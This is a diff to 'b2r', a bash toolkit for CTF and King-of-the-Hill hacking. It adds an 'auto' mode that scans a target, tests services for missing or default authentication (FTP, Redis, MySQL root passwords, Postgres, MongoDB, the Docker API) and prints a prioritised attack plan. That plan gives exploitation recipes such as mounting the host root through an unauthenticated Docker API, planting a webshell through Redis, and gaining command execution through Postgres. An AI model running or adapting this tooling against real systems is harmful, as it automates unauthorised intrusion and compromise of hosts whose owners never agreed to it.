@@ -3,7 +3,7 @@
 # Single-file bash. Zero deps beyond coreutils (+nmap/wordlists if present).
 # No AI, no external services — pure speed for CTF/KoTH/b2r boxes.
 set -u
-VERSION="2.0.0"
+VERSION="2.1.0"
 KING="${B2R_KING:-/root/king.txt}"
 NAME="${B2R_NAME:-}"
 STATE_DIR="${B2R_STATE:-/tmp/.b2r}"
@@ -13,6 +13,13 @@ die()  { printf '\033[31m[x]\033[0m %s\n' "$*" >&2; exit 1; }
 info() { printf '\033[32m[+]\033[0m %s\n' "$*"; }
 warn() { printf '\033[33m[!]\033[0m %s\n' "$*"; }
 hdr()  { printf '\033[36m=== %s ===\033[0m\n' "$*"; }
+OUT=""; VERBOSE=0
+say()  { printf '%s\n' "$*"; [ -n "$OUT" ] && printf '%s\n' "$*" >> "$OUT"; }
+vlog() { [ "$VERBOSE" = 1 ] && printf '\033[90m[.] %s\033[0m\n' "$*" >&2; return 0; }
+declare -a FINDINGS=()
+findg() { FINDINGS+=("$1|$2"); }
+_banner() { timeout 4 bash -c "exec 3<>/dev/tcp/$1/$2; head -c 300 <&3" 2>/dev/null | head -2; }
+_tcp1()   { timeout 3 bash -c "exec 3<>/dev/tcp/$1/$2 && printf '%b' \"$3\" >&3 && head -c 500 <&3" 2>/dev/null; }
 need_name() { [ -n "$NAME" ] || die "name required: B2R_NAME=you b2r $CMD  or  b2r $CMD <name>"; }
 is_root() { [ "$(id -u)" = 0 ]; }
 have()  { command -v "$1" >/dev/null 2>&1; }
@@ -21,9 +28,20 @@ have()  { command -v "$1" >/dev/null 2>&1; }
 # ---------------------------------------------------------- scan
 # Port scan: nmap if installed, otherwise raw /dev/tcp sweep of common ports.
 cmd_scan() {
-    local t="${1:-}"
-    [ -n "$t" ] || die "usage: b2r scan <target> [quick|full]"
-    local mode="${2:-quick}"
+    local t="" mode="quick" ports=""
+    while [ $# -gt 0 ]; do case "$1" in
+        -p|--ports) ports="$2"; shift 2;;
+        full|quick) mode="$1"; shift;;
+        *) t="$1"; shift;; esac; done
+    [ -n "$t" ] || die "usage: b2r scan <target> [quick|full] [-p ports]"
+    if [ -n "$ports" ]; then
+        local open=""
+        for p in ${ports//,/ }; do
+            (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && { echo "$p open"; open="$open $p"; } &
+        done; wait
+        [ -n "$open" ] && info "open:$open"
+        echo "$open" > "$STATE_DIR/ports"; return
+    fi
     if have nmap; then
         local syn="-sT"; is_root && syn="-sS"
         if [ "$mode" = full ]; then
@@ -117,8 +135,11 @@ cmd_enum() {
 # ---------------------------------------------------------- web
 # Embedded micro-wordlist dirbust + standard recon files.
 cmd_web() {
-    local url="${1%/}"
-    [ -n "$url" ] || die "usage: b2r web <url>   e.g. b2r web http://10.10.10.5/"
+    local url="" wl=""
+    while [ $# -gt 0 ]; do case "$1" in
+        -w|--wordlist) wl="$2"; shift 2;; *) url="$1"; shift;; esac; done
+    url="${url%/}"
+    [ -n "$url" ] || die "usage: b2r web <url> [-w wordlist]"
     have curl || warn "no curl — results limited"
     hdr "headers"
     curl -ksI --max-time 8 "$url" 2>/dev/null | head -10
@@ -127,14 +148,23 @@ cmd_web() {
         code=$(curl -ks -o /dev/null -w '%{http_code} %{size_download}' --max-time 6 "$url/$f" 2>/dev/null)
         case "$code" in 200\ *|301\ *|302\ *|401\ *|403\ *) printf '  /%-28s %s\n' "$f" "$code";; esac
     done
-    hdr "dirbust (built-in top list)"
-    local words="admin administrator login wp-login.php wp-admin dashboard panel api api/v1 swagger graphql backup backups old test dev staging config config.php database db dump.sql phpmyadmin pma console shell cmd upload uploads files static assets js css img images vendor node_modules .git .svn cgi-bin manager html status health metrics actuators actuator server-info debug trace jolokia jenkins script gitlab .well-known user users accounts mail portal intranet private secret hidden temp tmp misc include includes inc lib vendor composer.json package.json Dockerfile docker-compose.yml Makefile README.md CHANGELOG.txt"
+    hdr "dirbust"
     local hits=0
-    for w in $words; do
-        code=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$url/$w" 2>/dev/null)
-        case "$code" in 200|301|302|401|403)
-            printf '  /%-28s %s\n' "$w" "$code"; hits=$((hits+1));; esac
-    done
+    if [ -n "$wl" ] && [ -f "$wl" ]; then
+        info "custom wordlist: $wl ($(wc -l < "$wl") words)"
+        while IFS= read -r w; do
+            [ -z "$w" ] && continue
+            code=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$url/${w#/}" 2>/dev/null)
+            case "$code" in 200|301|302|401|403) printf '  /%-28s %s\n' "$w" "$code"; hits=$((hits+1));; esac
+        done < "$wl"
+    else
+        local words="admin administrator login wp-login.php wp-admin dashboard panel api api/v1 swagger graphql backup backups old test dev staging config config.php database db dump.sql phpmyadmin pma console shell cmd upload uploads files static assets js css img images vendor node_modules .git .svn cgi-bin manager html status health metrics actuators actuator server-info debug trace jolokia jenkins script gitlab .well-known user users accounts mail portal intranet private secret hidden temp tmp misc include includes inc lib vendor composer.json package.json Dockerfile docker-compose.yml Makefile README.md CHANGELOG.txt"
+        for w in $words; do
+            code=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$url/$w" 2>/dev/null)
+            case "$code" in 200|301|302|401|403)
+                printf '  /%-28s %s\n' "$w" "$code"; hits=$((hits+1));; esac
+        done
+    fi
     info "$hits hits — inspect manually; for real wordlists use dirsearch/gobuster/ffuf"
 }
 
@@ -212,6 +242,128 @@ cmd_privesc() {
     hdr "kernel sploits quick-check"
     uname -r | grep -qE '^2\.[46]\.' && warn "ancient kernel — dirtycow/mempodipper era"
     warn "auto: getcap + SUID → gtfobins.github.io | sudo -l → anything = instant root usually"
+}
+
+# ============================================================ AUTO
+cmd_auto() {
+    local t="" mode="quick"
+    while [ $# -gt 0 ]; do case "$1" in
+        full|quick) mode="$1"; shift;; -v) VERBOSE=1; shift;; *) t="$1"; shift;; esac; done
+    [ -n "$t" ] || die "usage: b2r auto <target> [quick|full] [-v]"
+    mkdir -p "$STATE_DIR"; : > "$STATE_DIR/auto.txt"; OUT="$STATE_DIR/auto.txt"
+    say "$(hdr "auto: $t ($mode)")"
+
+    local open=""
+    if have nmap; then
+        local syn="-sT"; is_root && syn="-sS"
+        info "nmap running..."
+        local top=1000; [ "$mode" = full ] && top=5000
+        open=$(nmap $syn -T4 --top-ports $top --open "$t" 2>/dev/null | awk '/^[0-9]+\/tcp open/{print $1}' | cut -d/ -f1 | tr '\n' ' ')
+    else
+        for p in 21 22 23 25 53 80 88 110 111 135 139 143 161 389 443 445 873 1080 1433 2049 2375 3306 3389 4369 5432 5900 5985 6379 8000 8080 8443 8888 9200 9418 11211 27017; do
+            (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && echo "$p"
+        done > /tmp/.b2r-ports.$$; open=$(tr '\n' ' ' < /tmp/.b2r-ports.$$); rm -f /tmp/.b2r-ports.$$
+    fi
+    [ -z "${open// /}" ] && die "no open ports on $t — try 'b2r auto $t full' or UDP"
+    say "open ports: $open"
+
+    for p in $open; do
+        echo; say "$(hdr "port $p")"
+        case "$p" in
+        21)
+            b=$(_banner "$t" 21); [ -n "$b" ] && say "banner: $b"
+            if have curl; then
+                r=$(curl -s --max-time 6 "ftp://anonymous:anonymous@$t/" --list-only 2>/dev/null | head -10)
+                [ -n "$r" ] && { say "ANON FTP LOGIN OK:"; say "$r"; findg 0 "ftp:$p anonymous login — grab everything, writable? upload shell"; }
+            fi;;
+        22|23|2222)
+            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"
+            [ "$p" = 22 ] && findg 2 "ssh:$p — needs creds, loot elsewhere first";;
+        80|81|443|3000|5000|5601|8000|8008|8080|8081|8088|8443|8888|9000|9001|9090|9200|9999)
+            proto=http; case "$p" in 443|8443) proto=https;; esac
+            if have curl; then
+                h=$(curl -ksI --max-time 6 "$proto://$t:$p/" 2>/dev/null)
+                printf '%s\n' "$h" | head -4
+                body=$(curl -ks --max-time 6 "$proto://$t:$p/" 2>/dev/null | head -c 4000)
+                title=$(printf '%s' "$body" | grep -oiE '<title>[^<]*' | head -1)
+                [ -n "$title" ] && say "title: ${title#<title>}"
+                [ "$p" = 9200 ] && { v=$(printf '%s' "$body" | grep -oE '"number"[^,]*' | head -1); [ -n "$v" ] && { say "elasticsearch $v"; findg 0 "elastic:$p unauth — loot indices, check RCE CVEs"; }; }
+                for f in robots.txt .git/HEAD .env phpinfo.php server-status; do
+                    c=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$proto://$t:$p/$f" 2>/dev/null)
+                    case "$c" in 200|301|302) say "  /$f -> $c"; [ "$f" = .git/HEAD ] && findg 0 "web:$p .git exposed — dump source"; [ "$f" = .env ] && findg 0 "web:$p .env exposed — creds";; esac
+                done
+                findg 1 "http:$p — 'b2r web $proto://$t:$p/' for full enum"
+            else
+                b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 1 "http?:$p"
+            fi;;
+        111|2049)
+            if have showmount; then
+                m=$(showmount -e "$t" 2>/dev/null); [ -n "$m" ] && { say "$m"; findg 0 "nfs exports — mount, check no_root_squash = root"; }
+            fi
+            findg 1 "rpc/nfs:$p — showmount -e $t";;
+        139|445)
+            if have smbclient; then
+                s=$(timeout 10 smbclient -N -L "//$t/" 2>/dev/null)
+                [ -n "$s" ] && { printf '%s\n' "$s"; findg 0 "smb:$p NULL session — smbclient //$t/SHARE -N, writable?"; }
+            fi
+            findg 1 "smb:$p — smbmap -H $t / enum4linux -a $t";;
+        873)
+            if have rsync; then
+                r=$(timeout 8 rsync --list-only "rsync://$t/" 2>/dev/null | head -10)
+                [ -n "$r" ] && { say "$r"; findg 0 "rsync:$p unauth modules — pull creds/files"; }
+            fi
+            findg 1 "rsync:$p";;
+        2375)
+            v=$(curl -ks --max-time 6 "http://$t:2375/version" 2>/dev/null | head -3)
+            [ -n "$v" ] && { say "$v"; findg 0 "DOCKER API UNAUTH :$p — docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt = INSTANT ROOT"; }
+            findg 1 "docker-api:$p";;
+        3306)
+            if have mysql; then
+                timeout 8 mysql -h "$t" -u root --skip-password -e 'select 1' >/dev/null 2>&1 && findg 0 "mysql:$p root no password"
+                timeout 8 mysql -h "$t" -u root -proot -e 'select 1' >/dev/null 2>&1 && findg 0 "mysql:$p root:root"
+            fi
+            b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 1 "mysql:$p";;
+        3389) findg 1 "rdp:$p — xfreerdp / BlueKeep on old";;
+        5432)
+            have psql && timeout 8 psql "postgresql://postgres@$t/postgres" -c 'select 1' </dev/null 2>/dev/null && findg 0 "pgsql:$p postgres no pass — COPY FROM PROGRAM = RCE"
+            findg 1 "pgsql:$p";;
+        5900|5901)
+            b=$(_tcp1 "$t" "$p" ''); [ -n "$b" ] && say "vnc: $b"
+            findg 1 "vnc:$p — check no-auth / hydra";;
+        5985|5986) findg 1 "winrm:$p — evil-winrm with any creds";;
+        6379)
+            r=$(_tcp1 "$t" "$p" 'PING\r\n')
+            if printf '%s' "$r" | grep -q PONG; then
+                say "redis PING -> PONG (NO AUTH)"
+                findg 0 "redis:$p NO AUTH — CONFIG SET dir+dbfilename -> webshell/ssh key = RCE"
+            else findg 1 "redis:$p"; fi;;
+        11211)
+            r=$(_tcp1 "$t" "$p" 'stats items\r\n' | head -5)
+            [ -n "$r" ] && { say "$r"; findg 0 "memcached:$p unauth — session/token loot"; }
+            findg 1 "memcached:$p";;
+        27017|27018)
+            if have mongosh || have mongo; then
+                mc=mongo; have mongosh && mc=mongosh
+                timeout 8 $mc --quiet --host "$t" --eval 'db.runCommand({listDatabases:1})' 2>/dev/null | head -8 && findg 0 "mongo:$p no auth"
+            fi
+            findg 1 "mongo:$p";;
+        25|110|143) b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 2 "mail:$p — VRFY enum, creds reuse";;
+        53)  findg 1 "dns:$p — dig axfr @$t DOMAIN (zone transfer)";;
+        389|636) findg 1 "ldap:$p — anonymous bind ldapsearch -x -H ldap://$t";;
+        4369) findg 1 "epmd:$p — erlang cookie brute";;
+        9418) findg 0 "git-daemon:$p — git clone git://$t/ loot source";;
+        *)   b=$(_banner "$t" "$p"); [ -n "$b" ] && say "banner: $b"; findg 2 "unknown:$p — nc -nv $t $p, searchsploit";;
+        esac
+    done
+
+    echo; say "$(hdr "ATTACK PLAN (priority)")"
+    i=1
+    for f in "${FINDINGS[@]}"; do sev="${f%%|*}"; txt="${f#*|}"
+        [ "$sev" = 0 ] && { say "  $(printf '\033[31m%s. [CRIT]\033[0m' $i) $txt"; i=$((i+1)); }; done
+    for f in "${FINDINGS[@]}"; do sev="${f%%|*}"; txt="${f#*|}"
+        [ "$sev" = 1 ] && { say "  $i. [med]  $txt"; i=$((i+1)); }; done
+    say ""
+    say "report saved: $STATE_DIR/auto.txt — hit a [CRIT], then 'b2r privesc' + 'b2r creds' on the shell"
 }
 
 # ============================================================ KOTH
@@ -328,10 +480,16 @@ cmd_install() { cp "$0" /usr/local/bin/b2r && chmod +x /usr/local/bin/b2r && inf
 usage() { cat <<EOF
 b2r v$VERSION — boot2root + King of the Hill toolkit (no AI, no deps)
 
-ATTACK (boot2root):
-  scan <target> [full]      port scan (nmap or bash /dev/tcp)
+ONE-SHOT:
+  auto <target> [full] [-v] FULL PIPELINE — scan, fingerprint, auto-test
+                            quick wins (anon ftp, redis, docker api, smb
+                            null, nfs, rsync, mongo, elastic…), prints a
+                            prioritized ATTACK PLAN + saves report
+
+ATTACK (manual):
+  scan <t> [full] [-p ports] port scan (nmap or bash /dev/tcp)
   enum <target>             per-service fingerprint + first-try hints
-  web <url>                 headers, std files, built-in dirbust
+  web <url> [-w wordlist]   headers, std files, dirbust (custom list ok)
   rev <lhost> [port]        reverse shell one-liners (all langs, b64 wrapper)
   listen [port]             nc listener (rlwrap auto) + tty hint
   tty                       tty upgrade cheat sheet
@@ -357,6 +515,7 @@ EOF
 CMD="${1:-}"; shift 2>/dev/null || true
 [ $# -gt 0 ] && [ -z "$NAME" ] && case "$CMD" in grab|grabd|harden|parry|parryd) NAME="$1"; shift;; esac
 case "$CMD" in
+    auto) cmd_auto "$@";;
     scan) cmd_scan "$@";;   enum) cmd_enum "$@";;   web) cmd_web "$@";;
     rev) cmd_rev "$@";;     listen) cmd_listen "$@";; tty) cmd_tty;;
     privesc) cmd_privesc;;  creds) cmd_creds;;
